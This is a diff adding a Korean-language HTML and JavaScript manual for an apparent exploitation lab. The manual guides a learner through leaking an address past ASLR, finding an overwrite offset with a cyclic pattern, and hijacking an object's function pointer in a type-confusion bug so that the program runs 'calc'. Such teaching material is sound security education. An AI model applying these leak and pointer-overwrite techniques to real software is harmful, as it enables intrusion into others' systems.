+    shown = out[pos + len(mark):pos + len(mark) + TEXT_MAX]
+    return struct.unpack_from("<I", shown, FN_OFF - TEXT_OFF)[0], shown
+
+def leak_run_tool():
+    sym = symbols(EXE_ASLR)
+    got, _ = leak(EXE_ASLR)
+    delta = sym["run_tool"] - sym["act_print"]
+    return (got + delta) & 0xFFFFFFFF`, pts:[
+ "cmd_print 는 <code>len</code> 칸(+4)을 글자 수로 읽는다. ActionObj 에서는 그 자리가 name 의 앞 4글자 \"prin\" 이라 아주 큰 수가 되고, 40 으로 잘려서 text 칸 전체가 출력된다.",
+ "ASLR 이 켜진 exe 는 부팅할 때마다 위치가 바뀌지만, 재부팅 전까지는 실행할 때마다 같은 곳에 올라간다. 그래서 한 번 누출한 주소를 다음 실행에 쓸 수 있다."] },
+values: { parts:[
+ [String.raw`load_values()`, "values.json 을 읽어 사전으로 돌려준다. 파일이 없으면 빈 사전"],
+ [String.raw`save_values(v)`, "사전을 values.json 에 쓴다"],
+ [String.raw`cmd_reset()`, "values.json 을 지운다"],
+],
+  file:"lab.py", fn:"load_values() · save_values() · cmd_reset()", code:String.raw`VALUES = os.path.join(HERE, "values.json")
+
+def load_values():
+    if os.path.exists(VALUES):
+        with open(VALUES, "r", encoding="utf-8") as f:
+            return json.load(f)
+    return {}
+
+def save_values(v):
+    with open(VALUES, "w", encoding="utf-8") as f:
+        json.dump(v, f, indent=2)
+
+def cmd_reset(args):
+    if os.path.exists(VALUES):
+        os.remove(VALUES)`, pts:[
+ "offset / set 명령이 찾은 값을 <code>values.json</code> 에 적어 두고, mark / exploit 이 다시 읽어 쓴다. 메모장으로 열어 볼 수 있다."] },
+};
+
+// ---------- 패턴 위치 계산 (lab.py 와 같은 방식) ----------
+function patternStr(n){let o="";const U="ABCDEFGHIJKLMNOPQRSTUVWXYZ",L="abcdefghijklmnopqrstuvwxyz",D="0123456789";
+  for(const a of U)for(const b of L)for(const c of D){o+=a+b+c;if(o.length>=n)return o.slice(0,n);}return o;}
+const PAT=patternStr(40);
+function handlerOffset(hex){ if(!/^[0-9A-F]{8}$/.test(hex))return -1;
+  let s="";for(let i=6;i>=0;i-=2)s+=String.fromCharCode(parseInt(hex.substr(i,2),16)); return PAT.indexOf(s); }
+
+// ---------- 상태 ----------
+const KEY="type_lab_manual_v1";
+let state={vals:{},done:{}};
+try{const s=JSON.parse(localStorage.getItem(KEY)||"null"); if(s&&s.vals&&s.done)state=s;}catch(e){}
+const openSrc={};
+function save(){try{localStorage.setItem(KEY,JSON.stringify(state));}catch(e){}}
+
+const NAMES={eip:"① EIP 값",obj:"② 객체 주소",run:"③ run_tool 주소"};
+function validHex(v){return /^[0-9A-F]{1,8}$/.test(v||"");}
+function fill(str,forCopy){
+  let missing=false;
+  const out=str.replace(/\{\{(\w+)\}\}/g,(m,k)=>{
+    const v=state.vals[k];
+    if(validHex(v))return forCopy?v:'<span class="val">'+v+'</span>';
+    missing=true; return forCopy?"":'<span class="ph">'+NAMES[k]+'</span>';
+  });
+  return {text:out,missing};
+}
+function esc(s){return s.replace(/&/g,"&amp;").replace(/</g,"&lt;").replace(/>/g,"&gt;");}
+
+// ---------- 렌더 ----------
+const WHERE={cmd:["w-cmd","CMD"],dbg:["w-dbg","x32dbg"],win:["w-win","Windows"],you:["w-you","탐색기"]};
+function render(){
+  const root=document.getElementById("stages"); root.innerHTML="";
+  STAGES.forEach(st=>{
+    const sec=document.createElement("section"); sec.className="panel"; sec.id=st.id;
+    let h='<header><span class="tag">공정 '+st.no+'</span><h2>'+st.name+'</h2><span class="small" style="flex:1">'+st.goal+'</span><span class="mono small" data-cnt="'+st.id+'"></span></header><div class="body"><div class="flow">';
+    st.steps.forEach((sp,i)=>{
+      const id=st.no+"-"+(i+1), w=WHERE[sp.w], done=!!state.done[id];
+      h+='<div class="step'+(done?" done":"")+'" id="step-'+id+'"><div class="hd"><span class="no">'+id+'</span><span class="where '+w[0]+'">'+w[1]+'</span><span class="ttl">'+sp.t+'</span>'
+        +'<label class="chk"><input type="checkbox" data-step="'+id+'"'+(done?" checked":"")+'>완료</label></div><div class="bd">';
+      if(sp.d)h+='<div class="do">'+fill(sp.d).text+'</div>';
+      if(sp.c)sp.c.split("\n").forEach(line=>{
+        const f=fill(esc(line));
+        h+='<div class="cmd"><pre>'+f.text+'</pre><button data-copy="'+esc(line).replace(/"/g,"&quot;")+'">'+(f.missing?"값 먼저 입력":"복사")+'</button></div>';
+      });
+      (sp.src||[]).forEach(k=>{h+=srcBlock(k,id);});
+      if(sp.see||sp.out){h+='<div class="see"><b class="l">보여야 하는 것</b>'+(sp.see?fill(sp.see).text:"")+(sp.out?'<pre>'+esc(sp.out)+'</pre>':"")+'</div>';}
+      if(sp.why)h+='<div class="why"><b>왜?</b> '+sp.why+'</div>';
+      h+='</div></div>';
+      const last=i===st.steps.length-1;
+      if(sp.q){
+        h+='<div class="arrow"></div><div class="dec"><div class="dia">확인</div><span class="q">'+sp.q+'</span></div>';
+        h+='<div class="decline"><span>NO</span></div><div class="fix"><b class="l">아니면</b><ul>'+sp.no.map(x=>"<li>"+fill(x).text+"</li>").join("")+'</ul></div>';
+        h+='<div class="arrow"><span>YES</span></div>';
+      }else h+='<div class="arrow"></div>';
+      if(last){
+        const nx=STAGES[STAGES.indexOf(st)+1];
+        h+='<div class="endcap">'+(nx?'공정 '+st.no+' 끝 → <a href="#'+nx.id+'">공정 '+nx.no+' '+nx.name+'</a>':'실습 끝')+'</div>';
+      }
+    });
+    h+='</div></div>'; sec.innerHTML=h; root.appendChild(sec);
+  });
+  progress();
+}
+function hl(code){
+  return esc(code).split("\n").map(l=>l.replace(/(^|\s)(#|\/\/|;)(\s.*)?$/,(m,a,b,c)=>a+'<span class="cm">'+b+(c||"")+'</span>')).join("\n");
+}
+function srcBlock(k,id){
+  const s=SRC[k], key=id+":"+k, open=!!openSrc[key];
+  return '<details class="src" data-src="'+key+'"'+(open?" open":"")+'><summary>소스 보기'+(s.label?" · "+s.label:"")+' <span class="fn">'+s.file+' · '+s.fn+'</span></summary>'
+    +'<pre>'+hl(s.code)+'</pre>'
+    +(s.cut?'<div class="cut">발췌본이다. 오류 처리와 안내 출력은 생략했다. 전체는 '+s.file+' 에서 함수 이름으로 찾는다.</div>':'')
+    +'<table class="parts"><thead><tr><th>이 부분</th><th>하는 일</th></tr></thead><tbody>'+s.parts.map(x=>'<tr><td>'+esc(x[0])+'</td><td>'+x[1]+'</td></tr>').join("")+'</tbody></table>'
+    +'<div class="ptshd">읽는 포인트</div>'
+    +'<ul class="pts">'+s.pts.map(x=>"<li>"+x+"</li>").join("")+'</ul></details>';
+}
+function progress(){
+  const m=document.getElementById("master"); let tot=0,dn=0;
+  let h='<a class="term" href="#s0">시작</a>';
+  STAGES.forEach(st=>{
+    const n=st.steps.length, d=st.steps.filter((_,i)=>state.done[st.no+"-"+(i+1)]).length; tot+=n; dn+=d;
+    h+='<a href="#'+st.id+'" class="'+(d===n?"done":"")+'"><b>공정 '+st.no+'</b>'+st.name+'<span class="cnt">'+(d===n?"✔ ":"")+d+' / '+n+'</span></a>';
+    const c=document.querySelector('[data-cnt="'+st.id+'"]'); if(c)c.textContent=d+" / "+n+" 완료";
+  });
+  h+='<a class="term'+(dn===tot?" done":"")+'" href="#s6">calc!</a>';
+  m.innerHTML=h;
+  document.getElementById("totalbar").style.width=(tot?dn/tot*100:0)+"%";
+  document.getElementById("totaltxt").textContent=dn+" / "+tot;
+}
+function calcHints(){
+  const ev=state.vals.eip||"", ce=document.getElementById("c_eip");
+  if(ev.length===8){const o=handlerOffset(ev); ce.textContent=o>=0?("글자 위치 "+o+" → 객체 +"+(o+8)):"패턴 값이 아님 (다시 읽기)"; ce.style.color=o>=0?"":"var(--ng)";}
+  else ce.textContent="";
+  const ov=state.vals.obj||"", co=document.getElementById("c_obj");
+  renderMap();
+  co.textContent=/^[0-9A-F]{8}$/.test(ov)?("fn 칸 = "+((parseInt(ov,16)+20)>>>0).toString(16).toUpperCase().padStart(8,"0")):"";
+}
+
+function renderMap(){
+  const ev=state.vals.eip||"", ov=state.vals.obj||"", rv=state.vals.run||"";
+  const eo=ev.length===8?handlerOffset(ev):-1, off=eo>=0?eo:12;
+  const obj=/^[0-9A-F]{8}$/.test(ov)?parseInt(ov,16):null;
+  const hx=n=>(n>>>0).toString(16).toUpperCase().padStart(8,"0");
+  const addr=d=>obj===null?("객체 + "+d):'<span class="val" style="background:#35507f">'+hx(obj+d)+'</span>';
+  const run=/^[0-9A-F]{8}$/.test(rv)?rv.match(/../g).reverse().join(" "):"run_tool 주소 (뒤집은 4바이트)";
+  const rows=[
+    ["+0 ~ +3", addr(0), "type = 1", "type (확인하지 않음)", "프로그램이 넣는 값 그대로", "c-x"],
+    ["+4 ~ +7", addr(4), "len = 글자 수", "name[0..3]", "프로그램이 넣는 값 그대로", "c-buf"],
+    ["+8 ~ +"+(7+off), addr(8), "text[0.."+(off-1)+"] ← 글자 0~"+(off-1), "name[4..15]", "'A' × "+off, "c-buf"],
+    ["<b>+"+(8+off)+" ~ +"+(11+off)+"</b>", addr(8+off), "<b>text["+off+".."+(off+3)+"]</b> ← 글자 "+off+"~"+(off+3), "<b>fn</b> — <code>call</code> 이 이 값으로 점프", "<code>"+run+"</code>", "c-h"],
+    ["<b>+"+(12+off)+" ~ +47</b>", addr(12+off), "<b>text["+(off+4)+"..39]</b> ← 글자 "+(off+4)+"~", "<b>arg</b> — 함수가 받는 문자열", "<code>63 61 6C 63 00</code> (\"calc\")", "c-s"],
+  ];
+  document.getElementById("mapbody").innerHTML=rows.map(r=>'<tr class="'+r[5]+'"><td class="m">'+r[0]+'</td><td class="m">'+r[1]+'</td><td>'+r[2]+'</td><td>'+r[3]+'</td><td>'+r[4]+'</td></tr>').join("");
+  document.getElementById("mapnote").innerHTML=(obj===null?"기록표 ② 객체 주소를 적으면 둘째 칸이 실제 주소로 바뀐다. ":"둘째 칸은 기록표 ② 로 계산한 실제 주소다(실행할 때마다 달라진다). ")
+    +(eo>=0?"위치는 기록표 ① 로 계산한 글자 위치 "+off+" 기준.":"위치는 이 빌드에서 확인된 글자 위치 12 기준(기록표 ① 을 적으면 내 값으로 다시 계산한다).");
+}
+
+// ---------- 이벤트 ----------
+["eip","obj","run"].forEach(k=>{
+  const el=document.getElementById("v_"+k); el.value=state.vals[k]||"";
+  el.addEventListener("input",()=>{
+    const v=el.value.toUpperCase().replace(/^0X/,"").replace(/[^0-9A-F]/g,""); el.value=v;
+    state.vals[k]=v; save(); calcHints();
+  });
+  el.addEventListener("change",render);
+});
+document.addEventListener("change",e=>{
+  const id=e.target.dataset&&e.target.dataset.step; if(!id)return;
+  state.done[id]=e.target.checked; save();
+  document.getElementById("step-"+id).classList.toggle("done",e.target.checked); progress();
+});
+document.addEventListener("click",e=>{
+  const b=e.target.closest("button[data-copy]"); if(!b)return;
+  const f=fill(b.dataset.copy,true);
+  if(f.missing){
+    const k=(b.dataset.copy.match(/\{\{(\w+)\}\}/g)||[]).map(x=>x.slice(2,-2)).find(x=>!validHex(state.vals[x]));
+    const el=document.getElementById("v_"+k); if(el){el.focus();const lb=el.closest("label");lb.classList.add("need");setTimeout(()=>lb.classList.remove("need"),1500);}
+    return;
+  }
+  const ok=()=>{const t=b.textContent;b.textContent="복사됨";setTimeout(()=>b.textContent=t,900);};
+  if(navigator.clipboard&&navigator.clipboard.writeText)navigator.clipboard.writeText(f.text).then(ok,()=>legacy(f.text,ok)); else legacy(f.text,ok);
+});
+function legacy(text,ok){const ta=document.createElement("textarea");ta.value=text;document.body.appendChild(ta);ta.select();try{document.execCommand("copy");ok();}catch(e){}ta.remove();}
+document.addEventListener("toggle",e=>{
+  const d=e.target; if(d.dataset&&d.dataset.src)openSrc[d.dataset.src]=d.open;
+},true);
+document.getElementById("srcall").addEventListener("click",e=>{
+  const all=[...document.querySelectorAll("details.src")], open=all.some(d=>!d.open);
+  all.forEach(d=>{d.open=open;});
+  e.target.textContent=open?"소스 모두 접기":"소스 모두 펼치기";
+});
+document.getElementById("resetbtn").addEventListener("click",()=>{
+  if(!confirm("체크 표시와 기록표 값을 모두 지울까요?"))return;
+  state={vals:{},done:{}}; save();
+  ["eip","obj","run"].forEach(k=>document.getElementById("v_"+k).value="");
+  calcHints(); render();
+});
+calcHints(); render();
+</script>
+</body>
+</html>
